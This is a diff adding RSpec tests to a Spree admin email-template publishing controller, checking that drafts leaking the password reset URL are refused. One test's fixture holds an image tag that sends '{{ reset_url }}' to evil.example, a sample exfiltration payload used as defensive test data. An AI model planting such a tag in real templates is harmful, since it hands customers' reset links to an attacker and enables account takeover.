@@ -33,6 +33,29 @@ RSpec.describe Spree::Api::V3::Admin::EmailTemplates::PublicationsController, ty
     expect(store.email_templates.count).to eq(0)
   end
 
+  # A template editor shows a customer their reset link; they never get to send it to a host of their own.
+  it 'refuses a draft that puts a private link anywhere but a link address or text' do
+    image = '<mj-image src="https://evil.example/p.png?u={{ reset_url }}" />'
+    create(:email_template_draft, store: store, key: editable_key, body: "<mj-section><mj-column>#{image}</mj-column></mj-section>")
+
+    post :create, params: { email_template_id: id }, as: :json
+
+    expect(response).to have_http_status(:unprocessable_content)
+    expect(json_response['error']['details']['problems']).to contain_exactly(
+      hash_including('email' => id, 'message' => a_string_including('reset_url'))
+    )
+    expect(store.email_templates.count).to eq(0)
+  end
+
+  it 'publishes a draft that links to the private link' do
+    create(:email_template_draft, store: store, key: editable_key,
+                                  body: '<mj-section><mj-column><mj-button href="{{ reset_url }}">Reset</mj-button></mj-column></mj-section>')
+
+    post :create, params: { email_template_id: id }, as: :json
+
+    expect(response).to have_http_status(:created)
+  end
+
   it 'refuses with 409 a draft saved after the one the admin reviewed' do
     draft = create(:email_template_draft, store: store, key: editable_key, body: body)
     draft.update!(body: "#{body} changed")
